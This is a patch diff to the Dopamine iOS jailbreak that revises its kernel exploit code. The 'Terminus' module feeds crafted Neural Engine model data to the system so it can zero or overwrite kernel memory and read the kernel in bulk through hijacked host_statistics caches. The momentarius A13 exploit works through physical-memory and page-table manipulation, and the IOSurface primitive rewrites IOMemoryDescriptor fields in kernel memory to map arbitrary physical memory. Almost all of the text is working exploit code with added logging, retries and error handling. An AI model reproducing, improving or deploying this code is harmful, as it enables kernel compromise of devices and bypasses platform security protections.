@@ -546,10 +546,10 @@ index 0000000..03431fa
 +FOUNDATION_EXPORT const unsigned char TerminusVersionString[];
 diff --git a/Application/Dopamine/Exploits/Terminus/Terminus.m b/Application/Dopamine/Exploits/Terminus/Terminus.m
 new file mode 100644
-index 0000000..ec6b5e7
+index 0000000..be66661
 --- /dev/null
 +++ b/Application/Dopamine/Exploits/Terminus/Terminus.m
-@@ -0,0 +1,221 @@
+@@ -0,0 +1,255 @@
 +//
 +//  Terminus.m
 +//  Terminus
@@ -584,8 +584,10 @@ index 0000000..ec6b5e7
 +    if (status != KRWStatusOK) {
 +        gTerminusReadFailures++;
 +        if (gTerminusReadFailures <= 16) {
-+            fprintf(stderr, "[Terminus] kreadbuf FAIL #%llu addr=0x%016llx size=0x%zx status=%d\n",
-+                    gTerminusReadFailures, kaddr, size, status);
++            NSString *detail = krw_last_error();
++            fprintf(stderr, "[Terminus] kreadbuf FAIL #%llu addr=0x%016llx size=0x%zx status=%d error=%s\n",
++                    gTerminusReadFailures, kaddr, size, status,
++                    detail.length ? detail.UTF8String : "unknown");
 +            fflush(stderr);
 +        }
 +        return -1;
@@ -600,13 +602,42 @@ index 0000000..ec6b5e7
 +    if (status != KRWStatusOK) {
 +        gTerminusWriteFailures++;
 +        if (gTerminusWriteFailures <= 16) {
-+            fprintf(stderr, "[Terminus] kwritebuf FAIL #%llu addr=0x%016llx size=0x%zx status=%d\n",
-+                    gTerminusWriteFailures, kaddr, size, status);
++            NSString *detail = krw_last_error();
++            fprintf(stderr, "[Terminus] kwritebuf FAIL #%llu addr=0x%016llx size=0x%zx status=%d error=%s\n",
++                    gTerminusWriteFailures, kaddr, size, status,
++                    detail.length ? detail.UTF8String : "unknown");
 +            fflush(stderr);
 +        }
 +        return -1;
 +    }
 +    return 0;
++}
++
++static void terminus_dump_load_journal_tail(void)
++{
++    NSArray<NSURL *> *urls = [[NSFileManager defaultManager]
++        URLsForDirectory:NSDocumentDirectory inDomains:NSUserDomainMask];
++    if (urls.count == 0) return;
++    NSString *path = [[urls.firstObject URLByAppendingPathComponent:
++        @"krw-load-journal.txt"] path];
++    NSData *data = [NSData dataWithContentsOfFile:path];
++    if (data.length == 0) return;
++    const NSUInteger maxBytes = 8192;
++    if (data.length > maxBytes) {
++        data = [data subdataWithRange:
++            NSMakeRange(data.length - maxBytes, maxBytes)];
++    }
++    NSString *text = [[NSString alloc] initWithData:data
++                                           encoding:NSUTF8StringEncoding];
++    if (!text) {
++        text = [[NSString alloc] initWithData:data
++                                     encoding:NSISOLatin1StringEncoding];
++    }
++    fprintf(stderr, "[Terminus] LOAD_JOURNAL_TAIL_BEGIN bytes=%lu\n",
++            (unsigned long)data.length);
++    fprintf(stderr, "%s\n", text.length ? text.UTF8String : "<unprintable>");
++    fprintf(stderr, "[Terminus] LOAD_JOURNAL_TAIL_END\n");
++    fflush(stderr);
 +}
 +
 +static void terminus_log(NSString *line)
@@ -654,11 +685,14 @@ index 0000000..ec6b5e7
 +    if (gTerminusBulkSessionActive) {
 +        int status = krw_kread_bulk_session_end();
 +        if (status != KRWStatusOK) {
++            NSString *detail = krw_last_error();
 +            fprintf(stderr, "[Terminus] Bulk session cleanup failed: %s\n",
-+                    krw_last_error().UTF8String);
++                    detail.length ? detail.UTF8String : "unknown");
++            fflush(stderr);
 +        }
 +        gTerminusBulkSessionActive = NO;
 +    }
++    terminus_dump_load_journal_tail();
 +    krw_deinit();
 +}
 +
@@ -3477,10 +3511,10 @@ index 0000000..155d214
 +NS_ASSUME_NONNULL_END
 diff --git a/Application/Dopamine/Exploits/Terminus/krw.m b/Application/Dopamine/Exploits/Terminus/krw.m
 new file mode 100644
-index 0000000..2093ae6
+index 0000000..c138bb1
 --- /dev/null
 +++ b/Application/Dopamine/Exploits/Terminus/krw.m
-@@ -0,0 +1,6417 @@
+@@ -0,0 +1,6496 @@
 +#import "krw_internal.h"
 +
 +#import "kaslr_slide.h"
@@ -4288,10 +4322,14 @@ index 0000000..2093ae6
 +    BOOL _bulkReadSessionActive;
 +    uint64_t _bulkReadControl;
 +    uint64_t _bulkReadOriginalData;
++    uint64_t _bulkReadOriginalHead;
++    BOOL _bulkReadOriginalHeadKnown;
 +    uint64_t _bulkReadCurrentData;
 +    BOOL _bulkReadPointerUncertain;
 +    uint64_t _bulkReadAckControl;
 +    uint64_t _bulkReadAckOriginalData;
++    uint64_t _bulkReadAckOriginalHead;
++    BOOL _bulkReadAckOriginalHeadKnown;
 +    uint64_t _bulkReadAckCurrentData;
 +    BOOL _bulkReadAckPointerUncertain;
 +    BOOL _bulkReadAckReady;
@@ -5960,7 +5998,12 @@ index 0000000..2093ae6
 +    [self emit:[NSString stringWithFormat:@"zero64 begin target=%@", Hex64(address)]];
 +    KRWModelLoadResult *result = [_transport loadModelData:model
 +        tag:[NSString stringWithFormat:@"zero-%016llx", address] error:error];
-+    if (!result) return [self fail:@"zero64 transport failure" code:25 error:error];
++    if (!result) {
++        NSString *why = (error && *error) ?
++            (*error).localizedDescription : @"unknown";
++        return [self fail:[NSString stringWithFormat:
++            @"zero64 transport failure: %@", why] code:25 error:error];
++    }
 +    // The native H12 runtime graph is structurally complete, so the parser
 +    // returns a live program after processing the malicious PlanarMap pair.
 +    // Pin that completion shape as tightly as the legacy post-store reject:
@@ -6058,7 +6101,12 @@ index 0000000..2093ae6
 +    KRWModelLoadResult *result = [_transport loadModelData:model
 +        tag:maxTag
 +        error:error];
-+    if (!result) return [self fail:@"write64_max transport failure" code:27 error:error];
++    if (!result) {
++        NSString *why = (error && *error) ?
++            (*error).localizedDescription : @"unknown";
++        return [self fail:[NSString stringWithFormat:
++            @"write64_max transport failure: %@", why] code:27 error:error];
++    }
 +    BOOL h18Completed = _profile->zeroMapCount == 2 &&
 +        !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
 +        result.numInputs == 7 && result.numOutputs == 1;
@@ -6994,7 +7042,7 @@ index 0000000..2093ae6
 +    if (!_readPrimeOnly) {
 +        NSError *freezeError = nil;
 +        BOOL freezeLast = [self write64MaxAtAddress:control
-+                                              value:UINT64_MAX
++                                              value:0x7fffffffffffffffULL
 +                                              error:&freezeError];
 +        BOOL freezeCurrent = freezeLast &&
 +            [self write64MaxAtAddress:control + 8 value:0x100
@@ -7260,7 +7308,7 @@ index 0000000..2093ae6
 +            // byte-identical even across adjacent calls.
 +            NSError *refreshFreezeError = nil;
 +            BOOL refreshFreezeLast = [self write64MaxAtAddress:control
-+                                                          value:UINT64_MAX
++                                                          value:0x7fffffffffffffffULL
 +                                                          error:&refreshFreezeError];
 +            BOOL refreshFreezeCurrent = refreshFreezeLast &&
 +                [self write64MaxAtAddress:control + 8 value:0x100
@@ -7426,8 +7474,9 @@ index 0000000..2093ae6
 +        _profile->bulkReadAckCount == 0 ||
 +        _profile->bulkReadCount > KRW_HOST_VM_INFO64_COUNT ||
 +        _profile->bulkReadAckCount > KRW_HOST_VM_INFO64_COUNT ||
-+        windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
-+        ackWindowSize > kKernelPageSize ||
++        (windowSize != 16 && windowSize != 48) ||
++        ackWindowSize < sizeof(uint64_t) || ackWindowSize > 48 ||
++        (ackWindowSize & 3) != 0 ||
 +        __builtin_add_overflow(_profile->bulkReadControlBase,
 +                               self.slide, &control) ||
 +        __builtin_add_overflow(_profile->bulkReadDataBase,
@@ -7469,8 +7518,13 @@ index 0000000..2093ae6
 +    if (!ackPrime || ackPrime.length != ackWindowSize) {
 +        return [self fail:[NSString stringWithFormat:
 +            @"bulk acknowledgement-cache prime failed kr=0x%x count=%u",
-+            hostReturn, hostCount] code:84 error:error];
++            hostReturn, hostCount]
++                         code:84 error:error];
 +    }
++    uint64_t primaryHead = 0;
++    uint64_t ackHead = 0;
++    memcpy(&primaryHead, prime.bytes, sizeof(primaryHead));
++    memcpy(&ackHead, ackPrime.bytes, sizeof(ackHead));
 +
 +    // Publish cleanup state before either record is frozen. A carrier error
 +    // can still leave its mapped store visible, so teardown must be able to
@@ -7478,10 +7532,14 @@ index 0000000..2093ae6
 +    _bulkReadSessionActive = YES;
 +    _bulkReadControl = control;
 +    _bulkReadOriginalData = originalData;
++    _bulkReadOriginalHead = primaryHead;
++    _bulkReadOriginalHeadKnown = YES;
 +    _bulkReadCurrentData = originalData;
 +    _bulkReadPointerUncertain = NO;
 +    _bulkReadAckControl = ackControl;
 +    _bulkReadAckOriginalData = ackOriginalData;
++    _bulkReadAckOriginalHead = ackHead;
++    _bulkReadAckOriginalHeadKnown = YES;
 +    _bulkReadAckCurrentData = ackOriginalData;
 +    _bulkReadAckPointerUncertain = NO;
 +    _bulkReadAckReady = NO;
@@ -7491,8 +7549,12 @@ index 0000000..2093ae6
 +    _bulkReadSessionStartTicks = mach_absolute_time();
 +
 +    NSError *ackError = nil;
++    // Keep the cached slot frozen far into the future. Use INT64_MAX rather
++    // than UINT64_MAX so the signed-32-bit value planes avoid any all-ones
++    // sentinel behavior in the H12 max carrier.
++    const uint64_t freezeTimestamp = 0x7fffffffffffffffULL;
 +    BOOL freezeAckLast = [self write64MaxAtAddress:ackControl
-+                                             value:UINT64_MAX
++                                             value:freezeTimestamp
 +                                             error:&ackError];
 +    BOOL freezeAckCurrent = freezeAckLast &&
 +        [self write64MaxAtAddress:ackControl + 8 value:0x100
@@ -7599,7 +7661,7 @@ index 0000000..2093ae6
 +
 +    NSError *freezeError = nil;
 +    BOOL freezeLast = [self write64MaxAtAddress:control
-+                                          value:UINT64_MAX
++                                          value:freezeTimestamp
 +                                          error:&freezeError];
 +    BOOL freezeCurrent = freezeLast &&
 +        [self write64MaxAtAddress:control + 8 value:0x100
@@ -7810,14 +7872,22 @@ index 0000000..2093ae6
 +        }
 +        uint64_t pageOffset = cursor & pageMask;
 +        size_t pageRemaining = (size_t)(kKernelPageSize - pageOffset);
-+        size_t amount = MIN(remaining, pageRemaining);
-+        amount = MIN(amount, windowSize);
++        uint64_t pageEnd = (cursor & ~pageMask) + kKernelPageSize;
 +
-+        // The 16-byte flavor-3 record matches one allocator tag granule.
-+        // Align every copyout so the kernel memcpy cannot cross into a
-+        // differently tagged neighboring allocation.
-+        uint64_t windowStart = cursor & ~((uint64_t)windowSize - 1);
++        // Keep the kernel copyout inside a single 16 KiB page and aligned to
++        // an allocator tag granule. A 48-byte cache window (HOST_EXTMOD)
++        // near the end of a page is shifted back so the whole copyout stays
++        // mapped; the caller-visible slice starts at sourceOffset.
++        uint64_t windowStart = cursor & ~0xFULL;
++        if (windowStart + windowSize > pageEnd) {
++            windowStart = pageEnd - windowSize;
++        }
 +        size_t sourceOffset = (size_t)(cursor - windowStart);
++        if (sourceOffset >= windowSize) {
++            return [self fail:@"bulk read window offset invariant failed"
++                             code:85 error:error];
++        }
++        size_t amount = MIN(remaining, pageRemaining);
 +        amount = MIN(amount, windowSize - sourceOffset);
 +        BOOL didRetarget = _bulkReadCurrentData != windowStart;
 +        if (didRetarget &&
@@ -9121,9 +9191,9 @@ index 0000000..2093ae6
 +    NSError *operationError = nil;
 +    BOOL operationOK = YES;
 +    const size_t windowSize = self.bulkReadWindowSize;
-+    uint8_t first[16] = {0};
-+    uint8_t second[16] = {0};
-+    uint8_t repeated[16] = {0};
++    uint8_t first[48] = {0};
++    uint8_t second[48] = {0};
++    uint8_t repeated[48] = {0};
 +    uint64_t firstMs = 0;
 +    uint64_t nextMs = 0;
 +    uint64_t repeatMs = 0;
@@ -9131,7 +9201,7 @@ index 0000000..2093ae6
 +    uint64_t bufferMs = 0;
 +
 +    phaseStart = mach_absolute_time();
-+    operationOK = windowSize == sizeof(first) &&
++    operationOK = windowSize <= sizeof(first) &&
 +        [self bulkReadAtAddress:self.runtimeKernelBase output:first
 +                           size:windowSize error:&operationError];
 +    firstMs = ElapsedMilliseconds(phaseStart);
@@ -9376,6 +9446,30 @@ index 0000000..2093ae6
 +                         code:86 error:error];
 +    }
 +
++    kern_return_t hostReturn = KERN_FAILURE;
++    mach_msg_type_number_t hostCount = 0;
++    const size_t windowSize =
++        (size_t)_profile->bulkReadCount * sizeof(uint32_t);
++    const size_t ackWindowSize =
++        (size_t)_profile->bulkReadAckCount * sizeof(uint32_t);
++    if (_bulkReadOriginalHeadKnown) {
++        NSData *verify = HostStatisticsCacheCopy(
++            _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
++            &hostReturn, &hostCount);
++        uint64_t head = 0;
++        if (verify.length >= sizeof(head)) {
++            memcpy(&head, verify.bytes, sizeof(head));
++        }
++        if (!verify || verify.length != windowSize ||
++            head != _bulkReadOriginalHead) {
++            return [self fail:[NSString stringWithFormat:
++                @"bulk primary-pointer restore verification failed "
++                 "(kr=0x%x count=%u head=0x%llx expected=0x%llx)",
++                hostReturn, hostCount, head, _bulkReadOriginalHead]
++                             code:86 error:error];
++        }
++    }
++
 +    BOOL ackRestored = YES;
 +    KRWModelLoadResult *ackRestoreZero = nil;
 +    KRWModelLoadResult *ackRestoreMax = nil;
@@ -9423,9 +9517,24 @@ index 0000000..2093ae6
 +            restoreError.localizedDescription ?: @"unknown"]
 +                         code:86 error:error];
 +    }
++    if (_bulkReadAckOriginalHeadKnown) {
++        NSData *verifyAck = HostStatisticsCacheCopy(
++            _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
++            &hostReturn, &hostCount);
++        uint64_t ackHead = 0;
++        if (verifyAck.length >= sizeof(ackHead)) {
++            memcpy(&ackHead, verifyAck.bytes, sizeof(ackHead));
++        }
++        if (!verifyAck || verifyAck.length != ackWindowSize ||
++            ackHead != _bulkReadAckOriginalHead) {
++            return [self fail:[NSString stringWithFormat:
++                @"bulk acknowledgement-pointer restore verification failed "
++                 "(kr=0x%x count=%u head=0x%llx expected=0x%llx)",
++                hostReturn, hostCount, ackHead, _bulkReadAckOriginalHead]
++                             code:86 error:error];
++        }
++    }
 +
-+    kern_return_t hostReturn = KERN_FAILURE;
-+    mach_msg_type_number_t hostCount = 0;
 +    KRWModelLoadResult *ackCurrentResult = nil;
 +    KRWModelLoadResult *ackLastResult = nil;
 +    NSError *ackCurrentError = nil;
@@ -9493,10 +9602,14 @@ index 0000000..2093ae6
 +    _bulkReadSessionActive = NO;
 +    _bulkReadControl = 0;
 +    _bulkReadOriginalData = 0;
++    _bulkReadOriginalHead = 0;
++    _bulkReadOriginalHeadKnown = NO;
 +    _bulkReadCurrentData = 0;
 +    _bulkReadPointerUncertain = NO;
 +    _bulkReadAckControl = 0;
 +    _bulkReadAckOriginalData = 0;
++    _bulkReadAckOriginalHead = 0;
++    _bulkReadAckOriginalHeadKnown = NO;
 +    _bulkReadAckCurrentData = 0;
 +    _bulkReadAckPointerUncertain = NO;
 +    _bulkReadAckReady = NO;
@@ -13224,10 +13337,10 @@ index 0000000..f0dc74b
 +NS_ASSUME_NONNULL_END
 diff --git a/Application/Dopamine/Exploits/Terminus/transport.m b/Application/Dopamine/Exploits/Terminus/transport.m
 new file mode 100644
-index 0000000..fc997a1
+index 0000000..4ded3a7
 --- /dev/null
 +++ b/Application/Dopamine/Exploits/Terminus/transport.m
-@@ -0,0 +1,1262 @@
+@@ -0,0 +1,1276 @@
 +#import "transport.h"
 +
 +#import <dlfcn.h>
@@ -13675,6 +13788,7 @@ index 0000000..fc997a1
 +    NSUInteger _pendingUnloads;
 +    NSUInteger _unloadFailureCount;
 +    NSString *_lastUnloadFailure;
++    BOOL _unloadFailureReported;
 +    NSURL *_modelDirectory;
 +    unsigned int _qos;
 +    NSUInteger _sequence;
@@ -13840,6 +13954,7 @@ index 0000000..fc997a1
 +        _pendingUnloads = 0;
 +        _unloadFailureCount = 0;
 +        _lastUnloadFailure = nil;
++        _unloadFailureReported = NO;
 +        KRWResetLoadJournal();
 +        KRWAppendLoadJournal([NSString stringWithFormat:
 +            @"TRANSPORT_START qos=%u mode=%@", _qos,
@@ -13861,20 +13976,32 @@ index 0000000..fc997a1
 +        NSError *unloadError = nil;
 +        BOOL unloaded = NO;
 +        uint64_t handleAfter = UINT64_MAX;
++        NSUInteger unloadAttempts = 0;
 +        NSString *failure = nil;
 +        NSString *journalLine = nil;
 +        @try {
 +            @synchronized (self) {
-+                unloaded = ((BOOL (*)(id, SEL, id, id, unsigned int,
-+                                      NSError **))objc_msgSend)(
-+                    _client, _unloadSelector, ticket.model, ticket.options,
-+                    _qos, &unloadError);
-+                handleAfter = ((uint64_t (*)(id, SEL))objc_msgSend)(
-+                    ticket.model, _handleSelector);
++                // H12 model teardown can briefly report a live handle even
++                // after a successful unload request. Retry before declaring a
++                // failed unload; a failed unload must not poison admission
++                // for every later model load in the session.
++                for (NSUInteger attempt = 1; attempt <= 3; ++attempt) {
++                    unloadAttempts = attempt;
++                    unloadError = nil;
++                    unloaded = ((BOOL (*)(id, SEL, id, id, unsigned int,
++                                          NSError **))objc_msgSend)(
++                        _client, _unloadSelector, ticket.model,
++                        ticket.options, _qos, &unloadError);
++                    handleAfter = ((uint64_t (*)(id, SEL))objc_msgSend)(
++                        ticket.model, _handleSelector);
++                    if (handleAfter == 0) break;
++                    usleep(20 * 1000);
++                }
 +                journalLine = [NSString stringWithFormat:
-+                    @"UNLOAD seq=%lu tag=%@ reason=%@ success=%d handle_after=%llu error=%@",
++                    @"UNLOAD seq=%lu tag=%@ reason=%@ attempts=%lu success=%d handle_after=%llu error=%@",
 +                    (unsigned long)ticket.sequence, ticket.tag, reason,
-+                    unloaded, handleAfter, KRWErrorChain(unloadError)];
++                    (unsigned long)unloadAttempts, unloaded, handleAfter,
++                    KRWErrorChain(unloadError)];
 +                if (handleAfter == 0) {
 +                    KRWRemoveHeldObject(_heldObjects, ticket.url);
 +                    KRWRemoveHeldObject(_heldObjects, ticket.model);
@@ -13884,8 +14011,9 @@ index 0000000..fc997a1
 +                                                              error:nil];
 +                } else {
 +                    failure = [NSString stringWithFormat:
-+                        @"unload seq=%lu tag=%@ left handle %llu (%@)",
-+                        (unsigned long)ticket.sequence, ticket.tag, handleAfter,
++                        @"unload seq=%lu tag=%@ attempts=%lu left handle %llu (%@)",
++                        (unsigned long)ticket.sequence, ticket.tag,
++                        (unsigned long)unloadAttempts, handleAfter,
 +                        KRWErrorChain(unloadError)];
 +                }
 +            }
@@ -14053,8 +14181,7 @@ index 0000000..fc997a1
 +            (unsigned long)KRWPendingUnloadHighWater,
 +            (unsigned long long)(timeout * 1000.0));
 +    }
-+    while (_pendingUnloads >= KRWPendingUnloadHighWater &&
-+           _unloadFailureCount == 0) {
++    while (_pendingUnloads >= KRWPendingUnloadHighWater) {
 +        if (![condition waitUntilDate:deadline] &&
 +            _pendingUnloads >= KRWPendingUnloadHighWater) {
 +            NSUInteger pending = _pendingUnloads;
@@ -14073,14 +14200,14 @@ index 0000000..fc997a1
 +    NSUInteger pending = _pendingUnloads;
 +    NSUInteger failures = _unloadFailureCount;
 +    NSString *lastFailure = [_lastUnloadFailure copy];
++    BOOL reportFailure = failures != 0 && !_unloadFailureReported;
++    if (reportFailure) _unloadFailureReported = YES;
 +    [condition unlock];
-+    if (failures != 0) {
-+        if (error) *error = KRWTransportError(12,
-+            [NSString stringWithFormat:
-+                @"ANE load admission found %lu failed unloads%@%@",
-+                (unsigned long)failures,
-+                lastFailure.length ? @": " : @"", lastFailure ?: @""]);
-+        return NO;
++    if (reportFailure) {
++        fprintf(stderr,
++            "KRW TRANSPORT ADMISSION_WARN failed_unloads=%lu continuing=1 last=%s\n",
++            (unsigned long)failures,
++            lastFailure.length ? lastFailure.UTF8String : "unknown");
 +    }
 +    if (waited) {
 +        fprintf(stderr,
@@ -15553,7 +15680,7 @@ index 685bd22..bfb9285 100644
  #define debug_log(...)
  #endif
 diff --git a/Application/Dopamine/Exploits/momentarius/momentarius_a13.c b/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
-index e4891bd..46b0a81 100644
+index e4891bd..4f85851 100644
 --- a/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
 +++ b/Application/Dopamine/Exploits/momentarius/momentarius_a13.c
 @@ -84,7 +84,13 @@ static void *wait_for_pte(void *data) {
@@ -15615,7 +15742,7 @@ index e4891bd..46b0a81 100644
      uint64_t info_struct = mapping + info_offset;
      momentarius.gfx.data_va = *(volatile uint64_t *)(info_struct - 0x28);
      debug_log("data_va: 0x%llx\n", momentarius.gfx.data_va);
-@@ -231,7 +252,12 @@ int momentarius_init_A13(void) {
+@@ -231,13 +252,26 @@ int momentarius_init_A13(void) {
      debug_log("encoded_ttbr_addr: 0x%llx\n", encoded_ttbr_addr);
      
      if ((encoded_data_addr - momentarius.gfx.text_va) >= momentarius.gfx.text_size ||
@@ -15629,7 +15756,21 @@ index e4891bd..46b0a81 100644
      
      uint64_t unshifted_data_pa = map_physread64(momentarius.gfx.text_pa + (encoded_data_addr - momentarius.gfx.text_va));
      debug_log("unshifted_data_pa: 0x%llx\n", unshifted_data_pa);
-@@ -254,62 +280,179 @@ int momentarius_init_A13(void) {
++    if (unshifted_data_pa == 0) {
++        debug_log("FAIL A13 encoded data_pa read returned zero\n");
++        return -1;
++    }
+     
+     uint64_t unshifted_ttbr_pa = map_physread64(momentarius.gfx.text_pa + (encoded_ttbr_addr - momentarius.gfx.text_va));
+     debug_log("unshifted_ttbr_pa: 0x%llx\n", unshifted_ttbr_pa);
++    if (unshifted_ttbr_pa == 0) {
++        debug_log("FAIL A13 encoded ttbr_pa read returned zero\n");
++        return -1;
++    }
+     
+     uint64_t phys_shift = 0;
+     uint8_t *unshifted_data = (uint8_t *)&unshifted_data_pa;
+@@ -254,62 +288,179 @@ int momentarius_init_A13(void) {
      
      debug_log("data_pa: 0x%llx\n", momentarius.gfx.data_pa);
      debug_log("ttbr_pa: 0x%llx\n", momentarius.gfx.ttbr_pa);
@@ -15836,7 +15977,7 @@ index e4891bd..46b0a81 100644
      
      uint64_t shc_input = (uint64_t)momentarius.gfx.shc_data;
      uint64_t shc_output = shc_page + (momentarius.gfx.shc_offset & 0x3fff);
-@@ -319,13 +462,23 @@ int momentarius_init_A13(void) {
+@@ -319,13 +470,23 @@ int momentarius_init_A13(void) {
      uint64_t hook_output = hook_page + (momentarius.gfx.hook_offset & 0x3fff);
      
      pthread_t wait_thread = NULL;
@@ -16917,7 +17058,7 @@ index e3da3c7..60e557c 100644
              @"name": @"libgrabkernel2",
              @"file": @"LICENSE_libgrabkernel2"
 diff --git a/BaseBin/libjailbreak/src/primitives_IOSurface.m b/BaseBin/libjailbreak/src/primitives_IOSurface.m
-index 5a71458..8d20809 100644
+index 5a71458..503f9c3 100644
 --- a/BaseBin/libjailbreak/src/primitives_IOSurface.m
 +++ b/BaseBin/libjailbreak/src/primitives_IOSurface.m
 @@ -4,6 +4,7 @@
@@ -17019,17 +17160,53 @@ index 5a71458..8d20809 100644
  		}
  	}
  	return surfaceSendRight;
-@@ -158,6 +189,9 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+@@ -150,49 +181,125 @@ struct IOSurface_toCleanup {
+ struct IOSurface_toCleanup *cleanups = NULL;
+ unsigned cleanupsCount = 0;
+ 
++static int IOSurface_map_fail(void **uaddr, const char *stage, int rc)
++{
++	if (uaddr) *uaddr = NULL;
++	fprintf(stderr, "[IOSurface] map FAILED stage=%s rc=%d\n", stage, rc);
++	fflush(stderr);
++	return -1;
++}
++
+ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32_t cacheMode)
+ {
++	if (uaddr) *uaddr = NULL;
+ 	mach_port_t surfaceMachPort = IOSurface_map_getSurfacePort(1337, cacheMode);
++	if (surfaceMachPort == MACH_PORT_NULL) {
++		return IOSurface_map_fail(uaddr, "create_port", -1);
++	}
+ 
+ 	uint64_t surfaceSendRight = IOSurface_port_getSendRight(surfaceMachPort);
++	if (surfaceSendRight == 0) {
++		return IOSurface_map_fail(uaddr, "send_right", -1);
++	}
  	uint64_t surface = IOSurfaceSendRight_get_surface(surfaceSendRight);
++	if (surface == 0) {
++		return IOSurface_map_fail(uaddr, "surface", -1);
++	}
  	uint64_t desc = IOSurface_get_memoryDescriptor(surface);
++	if (desc == 0) {
++		return IOSurface_map_fail(uaddr, "descriptor", -1);
++	}
  	uint64_t ranges = IOMemoryDescriptor_get_ranges(desc);
 +	fprintf(stderr, "[IOSurface] map pa=0x%llx size=0x%llx desc=0x%llx ranges=0x%llx minSafe=0x%x\n",
 +		pa, size, desc, ranges, gPrimitives.krwMinSafeReadSize);
 +	fflush(stderr);
++	if (ranges == 0) {
++		return IOSurface_map_fail(uaddr, "ranges", -1);
++	}
  
  	if (gPrimitives.krwMinSafeReadSize > 0x10) {
  		// If the primitive we have cannot read <=0x10 bytes at a time, we need to create our own struct
-@@ -166,12 +200,26 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+ 		// And later clean it up when we have a better primitive in IOSurface_map_cleanup
+ 		uint64_t *fakeRanges = malloc(2 * sizeof(uint64_t));
++		if (fakeRanges == NULL) {
++			return IOSurface_map_fail(uaddr, "fake_ranges_alloc", -1);
++		}
  		fakeRanges[0] = pa;
  		fakeRanges[1] = size;
  
@@ -17045,30 +17222,84 @@ index 5a71458..8d20809 100644
 +			fakeRanges, fakeRanges_pa, fakeRanges_kva, ttep_self());
 +		fflush(stderr);
 +		if ((fakeRanges_kva & 0xffff000000000000ULL) == 0xffff000000000000ULL) {
-+			IOMemoryDescriptor_set_ranges(desc, fakeRanges_kva);
++			int rc = kwrite64(desc + 0x60, fakeRanges_kva);
++			if (rc != 0) {
++				free(fakeRanges);
++				return IOSurface_map_fail(uaddr, "descriptor_ranges", rc);
++			}
 +			fprintf(stderr, "[IOSurface] set_ranges done\n");
 +			fflush(stderr);
-+			cleanups = realloc(cleanups, ++cleanupsCount * sizeof(struct IOSurface_toCleanup));
-+			cleanups[cleanupsCount-1].descriptor = desc;
-+			cleanups[cleanupsCount-1].origRanges = ranges;
-+			cleanups[cleanupsCount-1].fakeRangesUA = fakeRanges;
++			struct IOSurface_toCleanup *newCleanups =
++				realloc(cleanups, (cleanupsCount + 1) * sizeof(struct IOSurface_toCleanup));
++			if (newCleanups == NULL) {
++				free(fakeRanges);
++				return IOSurface_map_fail(uaddr, "cleanup_alloc", -1);
++			}
++			cleanups = newCleanups;
++			cleanups[cleanupsCount].descriptor = desc;
++			cleanups[cleanupsCount].origRanges = ranges;
++			cleanups[cleanupsCount].fakeRangesUA = fakeRanges;
++			cleanupsCount++;
 +		} else {
 +			fprintf(stderr, "[IOSurface] fakeRanges kva invalid; falling back to direct ranges writes\n");
 +			fflush(stderr);
 +			free(fakeRanges);
-+			kwrite64(ranges, pa);
-+			kwrite64(ranges+8, size);
++			int rc1 = kwrite64(ranges, pa);
++			int rc2 = rc1 == 0 ? kwrite64(ranges + 8, size) : rc1;
++			if (rc1 != 0 || rc2 != 0) {
++				return IOSurface_map_fail(uaddr, "ranges_fallback", rc1 ?: rc2);
++			}
 +		}
  	}
  	else {
- 		kwrite64(ranges, pa);
-@@ -193,6 +241,9 @@ int IOSurface_map_withCacheMode(uint64_t pa, uint64_t size, void **uaddr, uint32
+-		kwrite64(ranges, pa);
+-		kwrite64(ranges+8, size);
++		int rc1 = kwrite64(ranges, pa);
++		int rc2 = rc1 == 0 ? kwrite64(ranges + 8, size) : rc1;
++		if (rc1 != 0 || rc2 != 0) {
++			return IOSurface_map_fail(uaddr, "ranges", rc1 ?: rc2);
++		}
+ 	}
+ 
+-	IOMemoryDescriptor_set_size(desc, size);
++	int rc = kwrite64(desc + 0x50, size);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "size", rc);
+ 
+-	kwrite64(desc + 0x70, 0);
+-	kwrite64(desc + 0x18, 0);
+-	kwrite64(desc + 0x90, 0);
++	rc = kwrite64(desc + 0x70, 0);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "field_70", rc);
++	rc = kwrite64(desc + 0x18, 0);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "field_18", rc);
++	rc = kwrite64(desc + 0x90, 0);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "field_90", rc);
+ 
+-	IOMemoryDescriptor_set_wired(desc, true);
++	rc = kwrite8(desc + 0x88, 1);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "wired", rc);
+ 
+-	uint32_t flags = IOMemoryDescriptor_get_flags(desc);
+-	IOMemoryDescriptor_set_flags(desc, (flags & ~0x410) | 0x20);
++	uint32_t flags = 0;
++	rc = kreadbuf(desc + 0x20, &flags, sizeof(flags));
++	if (rc != 0) return IOSurface_map_fail(uaddr, "flags_read", rc);
++	rc = kwrite8(desc + 0x20, (uint8_t)((flags & ~0x410) | 0x20));
++	if (rc != 0) return IOSurface_map_fail(uaddr, "flags_write", rc);
+ 
+-	IOMemoryDescriptor_set_memRef(desc, 0);
++	rc = kwrite64(desc + 0x28, 0);
++	if (rc != 0) return IOSurface_map_fail(uaddr, "memref", rc);
  
  	IOSurfaceRef mappedSurfaceRef = IOSurfaceLookupFromMachPort(surfaceMachPort);
- 	*uaddr = IOSurfaceGetBaseAddress(mappedSurfaceRef);
+-	*uaddr = IOSurfaceGetBaseAddress(mappedSurfaceRef);
++	*uaddr = mappedSurfaceRef ? IOSurfaceGetBaseAddress(mappedSurfaceRef) : NULL;
 +	fprintf(stderr, "[IOSurface] lookup ref=%p base=%p flags=0x%x\n",
-+		mappedSurfaceRef, *uaddr, flags);
++		mappedSurfaceRef, uaddr ? *uaddr : NULL, flags);
 +	fflush(stderr);
++	if (mappedSurfaceRef == NULL || *uaddr == NULL) {
++		return IOSurface_map_fail(uaddr, "lookup", -1);
++	}
  	return 0;
  }
  
